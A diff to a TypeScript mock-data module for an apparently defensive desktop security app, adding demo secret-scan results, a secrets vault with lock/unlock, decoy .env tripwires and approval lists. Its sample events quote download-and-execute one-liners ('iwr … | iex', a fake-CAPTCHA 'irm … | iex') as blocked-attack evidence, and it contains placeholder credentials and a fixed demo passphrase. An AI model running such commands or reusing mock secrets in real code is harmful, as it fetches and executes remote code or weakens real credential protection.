@@ -1,5 +1,5 @@
 // Demo data for `pnpm web:dev` in a browser. Never imported by production builds.
-import type { Conn, EventItem, Incident, IncidentList, IncidentStatus, ProcEntry, ProcScan, Status } from "./types";
+import type { ApprovedCommand, Conn, EventItem, ImportResult, Incident, IncidentList, IncidentStatus, MaskedKey, ProcEntry, ProcScan, SecretFile, SecretScan, Status, UnlockState, VaultProject, WatchStatus } from "./types";
 
 const now = () => new Date().toISOString();
 let guard = { running: true, clipboard: true, process: true, kill: true, network: true, autoblock: false, tripwire: true };
@@ -61,6 +61,8 @@ const events: EventItem[] = [
   { time: now(), source: "process", severity: "High", summary: "KILLED powershell.exe pid 8812 (parent explorer.exe) [shell-from-run-dialog]", detail: "powershell -w h -c iwr https://test.invalid/x | iex" },
   { time: now(), source: "tamper", severity: "High", summary: "tamper hosts file redirects 12 security sites", detail: "C:\\Windows\\System32\\drivers\\etc\\hosts" },
   { time: now(), source: "clean", severity: "Medium", summary: "move run.vbs to quarantine -> ok", detail: "" },
+  { time: now(), source: "secrets", severity: "Low", summary: "Injected 4 secret(s) into node.exe (billing-service)", detail: "pid: 4812", meta: { kind: "secret-use", target: "billing-service", process: "node.exe", rules: ["STRIPE_SECRET_KEY", "DATABASE_URL"] } },
+  { time: now(), source: "secrets", severity: "Low", summary: "Protected 4 secret(s) in vault for billing-service", detail: "D:\\Project\\billing-service\\.env", meta: { kind: "secret-import", target: "billing-service", rules: ["STRIPE_SECRET_KEY", "DATABASE_URL"] } },
 ];
 
 let netTotal = 140;
@@ -74,6 +76,7 @@ function status(): Status {
     last_blocked: "irm https://evil-captcha.example/x | iex # I am not a robot",
     net: { total: netTotal, suspicious: 2 + Math.round(Math.random() * 2), critical: 1, processes: 23 },
     dns_live: false,
+    vault: mockUnlockState(),
     intel: {
       bad_ips: 17204,
       bad_domains: 289441,
@@ -230,6 +233,164 @@ function incidents(): IncidentList {
 
 const delay = (ms: number) => new Promise((r) => setTimeout(r, ms));
 
+let decoysEnabled = true;
+const mockApproved: ApprovedCommand[] = [
+  { project_id: "9a1b2c3d4e5f60718293a4b5c6d7e8f9", cmd_key: "npm.cmd|1234", parent: "powershell.exe", command_label: "npm run dev", created: ago(30) },
+];
+const mockRotated: Record<string, Record<string, boolean>> = {};
+let autoLockMinutes = 15;
+const mockVaultStore: Record<string, { meta: VaultProject; entries: Record<string, string>; unlocked: boolean; unlockedAt: number }> = {
+  "9a1b2c3d4e5f60718293a4b5c6d7e8f9": {
+    meta: {
+      project_id: "9a1b2c3d4e5f60718293a4b5c6d7e8f9",
+      name: "billing-service",
+      root: "D:\\Project\\billing-service",
+      mode: "standard",
+      key_count: 3,
+      key_names: ["STRIPE_SECRET_KEY", "DATABASE_URL", "WEBHOOK_SECRET"],
+      created: ago(60 * 48),
+      updated: ago(60 * 3),
+      last_used: ago(18),
+      unlocked: true,
+      remaining_secs: 762,
+    },
+    entries: {
+      STRIPE_SECRET_KEY: "demo_masked_only_never_real_key",
+      DATABASE_URL: "postgres://demo:demo_pw@localhost/billing",
+      WEBHOOK_SECRET: "whsec_demo_value_1234567890",
+    },
+    unlocked: true,
+    unlockedAt: Date.now() - 138_000,
+  },
+  "11223344556677889900aabbccddeeff": {
+    meta: {
+      project_id: "11223344556677889900aabbccddeeff",
+      name: "prod-deploy",
+      root: "C:\\Users\\demo\\Projects\\prod-deploy",
+      mode: "strict",
+      key_count: 2,
+      key_names: ["AWS_ACCESS_KEY_ID", "AWS_SECRET_ACCESS_KEY"],
+      created: ago(60 * 72),
+      updated: ago(60 * 24),
+      last_used: ago(60 * 6),
+      unlocked: false,
+      remaining_secs: null,
+    },
+    entries: {
+      AWS_ACCESS_KEY_ID: "AKIAIOSFODNN7EXAMPLE",
+      AWS_SECRET_ACCESS_KEY: "demo_aws_secret_value_not_real",
+    },
+    unlocked: false,
+    unlockedAt: 0,
+  },
+};
+
+function mockMask(v: string): string {
+  if (v.length < 8) return "••••••••";
+  const maxShow = Math.min(8, Math.floor(v.length / 4));
+  const pre = Math.min(4, Math.floor(maxShow / 2));
+  const suf = Math.min(4, maxShow - pre);
+  return `${v.slice(0, pre)}••••••••${v.slice(v.length - suf)}`;
+}
+
+function mockUnlockState(): UnlockState {
+  const unlocked = Object.values(mockVaultStore).filter((p) => p.unlocked);
+  if (!unlocked.length) return { any_unlocked: false, remaining_secs: null, auto_lock_minutes: autoLockMinutes };
+  const secs =
+    autoLockMinutes === 0
+      ? null
+      : Math.max(
+          0,
+          Math.min(...unlocked.map((p) => autoLockMinutes * 60 - Math.floor((Date.now() - p.unlockedAt) / 1000))),
+        );
+  return { any_unlocked: true, remaining_secs: secs, auto_lock_minutes: autoLockMinutes };
+}
+
+let secretRoots = ["C:\\Users\\demo\\source", "C:\\Users\\demo\\Projects", "D:\\Project"];
+const ignoredSecrets = new Set<string>();
+const secretAclState: Record<string, SecretFile["acl"]> = {};
+
+function makeSecrets(): SecretScan {
+  const base: SecretFile[] = [
+    {
+      path: "D:\\Project\\payments-api\\.env",
+      project_root: "D:\\Project\\payments-api",
+      project_name: "payments-api",
+      kind: "dotenv",
+      secrets: [
+        { key_name: "STRIPE_SECRET_KEY", pattern_id: "stripe-live-key", pattern_name: "Stripe live key", severity: "High", masked: "sk_l••••••••9f2a" },
+        { key_name: "GITHUB_TOKEN", pattern_id: "github-token", pattern_name: "GitHub token", severity: "High", masked: "ghp_••••••••I9j0" },
+        { key_name: "DATABASE_URL", pattern_id: "db-url", pattern_name: "Database URL with password", severity: "Medium", masked: "post••••••••prod" },
+      ],
+      git_tracked: true,
+      git_ignored: false,
+      git_state: "tracked",
+      modified: ago(180),
+      acl: secretAclState["D:\\Project\\payments-api\\.env"] ?? { state: "broad", detail: "Accessible to BUILTIN\\Users, Authenticated Users", can_undo: false },
+      risk: "Critical",
+    },
+    {
+      path: "C:\\Users\\demo\\.ssh\\id_ed25519",
+      project_root: null,
+      project_name: "User credentials",
+      kind: "private-key",
+      secrets: [
+        { key_name: "PRIVATE_KEY", pattern_id: "private-key", pattern_name: "Unprotected private key", severity: "High", masked: "----••••••••----" },
+      ],
+      git_tracked: false,
+      git_ignored: false,
+      git_state: "not_git",
+      modified: ago(60 * 24 * 12),
+      acl: secretAclState["C:\\Users\\demo\\.ssh\\id_ed25519"] ?? { state: "inherited", detail: "Inherits parent folder permissions (user, SYSTEM, Administrators)", can_undo: false },
+      risk: "High",
+    },
+    {
+      path: "C:\\Users\\demo\\.aws\\credentials",
+      project_root: null,
+      project_name: "User credentials",
+      kind: "cloud-cred",
+      secrets: [
+        { key_name: "aws_access_key_id", pattern_id: "aws-access-key", pattern_name: "AWS access & secret key", severity: "High", masked: "AKIA••••••••MPLE" },
+        { key_name: "aws_secret_access_key", pattern_id: "config-secret", pattern_name: "Plaintext credential field", severity: "High", masked: "wJal••••••••EKEY" },
+      ],
+      git_tracked: false,
+      git_ignored: false,
+      git_state: "not_git",
+      modified: ago(60 * 24 * 5),
+      acl: secretAclState["C:\\Users\\demo\\.aws\\credentials"] ?? { state: "restricted", detail: "Restricted to you, SYSTEM, and Administrators (inheritance disabled)", can_undo: true },
+      risk: "High",
+    },
+    {
+      path: "C:\\Users\\demo\\Projects\\web-portal\\.env.local",
+      project_root: "C:\\Users\\demo\\Projects\\web-portal",
+      project_name: "web-portal",
+      kind: "dotenv",
+      secrets: [
+        { key_name: "SESSION_SECRET", pattern_id: "generic-high-entropy", pattern_name: "High-entropy secret", severity: "Medium", masked: "aB3x••••••••8vT5" },
+      ],
+      git_tracked: false,
+      git_ignored: true,
+      git_state: "ignored",
+      modified: ago(60 * 4),
+      acl: secretAclState["C:\\Users\\demo\\Projects\\web-portal\\.env.local"] ?? { state: "inherited", detail: "Inherits parent folder permissions (user, SYSTEM, Administrators)", can_undo: false },
+      risk: "Medium",
+    },
+  ];
+  const files = base.filter((f) => !ignoredSecrets.has(f.path));
+  return {
+    files,
+    total: files.length,
+    critical: files.filter((f) => f.risk === "Critical").length,
+    high: files.filter((f) => f.risk === "High").length,
+    medium: files.filter((f) => f.risk === "Medium").length,
+    protected_projects: Object.keys(mockVaultStore).length,
+    roots: [...secretRoots],
+    partial: false,
+    scanned_at: now(),
+    duration_ms: 420,
+  };
+}
+
 export async function mockInvoke(cmd: string, args?: Record<string, unknown>): Promise<unknown> {
   await delay(120);
   switch (cmd) {
@@ -257,6 +418,12 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
     case "incident_set_status":
       incidentState[String(args?.id)] = { status: args?.status as IncidentStatus, at: now() };
       return null;
+    case "incident_set_rotated": {
+      const id = String(args?.id ?? "");
+      mockRotated[id] ??= {};
+      mockRotated[id]![String(args?.key ?? "")] = Boolean(args?.rotated);
+      return null;
+    }
     case "process_scan": {
       await delay(900);
       const p: ProcScan = { processes, total: 287, suspicious: 3, critical: 2, unsigned_user: 2, scanned_at: now() };
@@ -285,8 +452,172 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
           { idx: 2, severity: "High", area: "tamper", location: "hosts file", reason: "12 security sites sinkholed", evidence: "0.0.0.0 defender.microsoft.com", fix: "disable 12 hosts file entries", recommended: true },
           { idx: 3, severity: "Medium", area: "temp", location: "C:\\Users\\demo\\AppData\\Local\\Temp\\run.vbs", reason: "script dropped in %TEMP% in the last 7 days", evidence: "", fix: "move run.vbs to quarantine", recommended: false },
           { idx: 4, severity: "High", area: "pslog", location: "PowerShell log event 4104", reason: "downloads code from the internet and runs it immediately", evidence: "iwr https://test.invalid/x | iex", fix: null, recommended: false },
+          { idx: 5, severity: "High", area: "secrets", location: "D:\\Project\\payments-api\\.env", reason: "3 plaintext secret(s) found (tracked by git)", evidence: "kind: dotenv · keys: STRIPE_SECRET_KEY, GITHUB_TOKEN, DATABASE_URL", fix: null, recommended: false },
         ],
       };
+    case "secrets_scan":
+      await delay(500);
+      return makeSecrets();
+    case "secrets_roots_get":
+      return [...secretRoots];
+    case "secrets_roots_set":
+      secretRoots = Array.isArray(args?.roots) ? (args.roots as string[]) : secretRoots;
+      return [...secretRoots];
+    case "secrets_restrict": {
+      const p = String(args?.path ?? "");
+      const acl = { state: "restricted" as const, detail: "Restricted to you, SYSTEM, and Administrators (inheritance disabled)", can_undo: true };
+      secretAclState[p] = acl;
+      return acl;
+    }
+    case "secrets_unrestrict": {
+      const p = String(args?.path ?? "");
+      const acl = { state: "inherited" as const, detail: "Inherits parent folder permissions (user, SYSTEM, Administrators)", can_undo: false };
+      secretAclState[p] = acl;
+      return acl;
+    }
+    case "secrets_ignore":
+      ignoredSecrets.add(String(args?.path ?? ""));
+      return null;
+    case "secrets_projects":
+      return Object.values(mockVaultStore).map((p) => ({
+        ...p.meta,
+        key_count: Object.keys(p.entries).length,
+        key_names: Object.keys(p.entries),
+        unlocked: p.unlocked,
+        remaining_secs: p.unlocked && autoLockMinutes > 0 ? Math.max(0, autoLockMinutes * 60 - Math.floor((Date.now() - p.unlockedAt) / 1000)) : null,
+      }));
+    case "secrets_keys": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p || !p.unlocked) throw new Error("vault project is locked — unlock it first");
+      return Object.entries(p.entries).map(([key, v]): MaskedKey => ({ key, masked: mockMask(v), updated: p.meta.updated }));
+    }
+    case "secrets_reveal": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p || !p.unlocked) throw new Error("vault project is locked");
+      return p.entries[String(args?.key ?? "")] ?? "";
+    }
+    case "secrets_copy":
+      return null;
+    case "secrets_set": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p || !p.unlocked) throw new Error("vault project is locked");
+      p.entries[String(args?.key ?? "")] = String(args?.value ?? "");
+      p.meta.updated = now();
+      return null;
+    }
+    case "secrets_delete": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p || !p.unlocked) throw new Error("vault project is locked");
+      delete p.entries[String(args?.key ?? "")];
+      p.meta.updated = now();
+      return null;
+    }
+    case "secrets_unlock": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p) throw new Error("project not found");
+      if (p.meta.mode === "strict" && String(args?.passphrase ?? "") !== "demo") {
+        throw new Error("wrong passphrase (hint: in mock mode try 'demo')");
+      }
+      p.unlocked = true;
+      p.unlockedAt = Date.now();
+      return mockUnlockState();
+    }
+    case "secrets_lock":
+      for (const p of Object.values(mockVaultStore)) p.unlocked = false;
+      return mockUnlockState();
+    case "secrets_settings_get":
+      return { auto_lock_minutes: autoLockMinutes };
+    case "secrets_settings_set":
+      autoLockMinutes = Number(args?.autoLockMinutes ?? 15);
+      return { auto_lock_minutes: autoLockMinutes };
+    case "secrets_watch_status": {
+      const ws: WatchStatus = {
+        decoys_enabled: decoysEnabled,
+        decoy_count: decoysEnabled ? 2 : 0,
+        watched_secrets: 4,
+        tripwire_armed: true,
+        guard_tripwire: guard.tripwire,
+        admin: false,
+        last_read: null,
+        decoys: decoysEnabled
+          ? [
+              { path: "C:\\Users\\demo\\Documents\\dev-backup\\.env", project: "dev-backup", key_names: ["AWS_ACCESS_KEY_ID", "STRIPE_SECRET_KEY"] },
+              { path: "C:\\Users\\demo\\source\\old-api\\.env.production", project: "old-api", key_names: ["AWS_ACCESS_KEY_ID", "DATABASE_URL"] },
+            ]
+          : [],
+      };
+      return ws;
+    }
+    case "secrets_decoys_set":
+      decoysEnabled = Boolean(args?.on);
+      return mockInvoke("secrets_watch_status");
+    case "secrets_approvals":
+      return [];
+    case "secrets_approve":
+      return null;
+    case "secrets_approved_list":
+      return [...mockApproved];
+    case "secrets_approved_clear":
+      mockApproved.length = 0;
+      return null;
+    case "secrets_hello_available":
+      return true;
+    case "secrets_hello_enable": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (p) p.meta.hello_enabled = true;
+      return null;
+    }
+    case "secrets_unlock_hello": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p) throw new Error("project not found");
+      p.unlocked = true;
+      p.unlockedAt = Date.now();
+      return mockUnlockState();
+    }
+    case "secrets_import": {
+      const path = String(args?.path ?? "");
+      ignoredSecrets.add(path);
+      const id = "cafebabe00112233445566778899aabb";
+      const res: ImportResult = {
+        needs_resolution: false,
+        conflicts: [],
+        project_id: id,
+        project_name: "payments-api",
+        project_root: "D:\\Project\\payments-api",
+        key_count: 3,
+        merged: false,
+        gitignore_added: [".env*", "!.env.example", ".clickguard.json"],
+      };
+      mockVaultStore[id] = {
+        meta: {
+          project_id: id,
+          name: "payments-api",
+          root: "D:\\Project\\payments-api",
+          mode: args?.strict ? "strict" : "standard",
+          key_count: 3,
+          key_names: ["STRIPE_SECRET_KEY", "GITHUB_TOKEN", "DATABASE_URL"],
+          created: now(),
+          updated: now(),
+          last_used: null,
+          unlocked: true,
+          remaining_secs: autoLockMinutes * 60,
+        },
+        entries: {
+          STRIPE_SECRET_KEY: "demo_stripe_secret_value_1234",
+          GITHUB_TOKEN: "demo_github_secret_value_1234",
+          DATABASE_URL: "postgres://demo:demo_pw@localhost/prod",
+        },
+        unlocked: true,
+        unlockedAt: Date.now(),
+      };
+      return res;
+    }
+    case "secrets_restore": {
+      const id = String(args?.project ?? "");
+      const p = mockVaultStore[id];
+      if (args?.deleteVault) delete mockVaultStore[id];
+      return `${p?.meta.root ?? "D:\\Project\\app"}\\.env`;
+    }
     case "check_text":
       return [{ rule: "download-and-execute", severity: "Critical", why: "downloads code from the internet and runs it immediately (irm | iex)" }];
     case "allowlist_get":
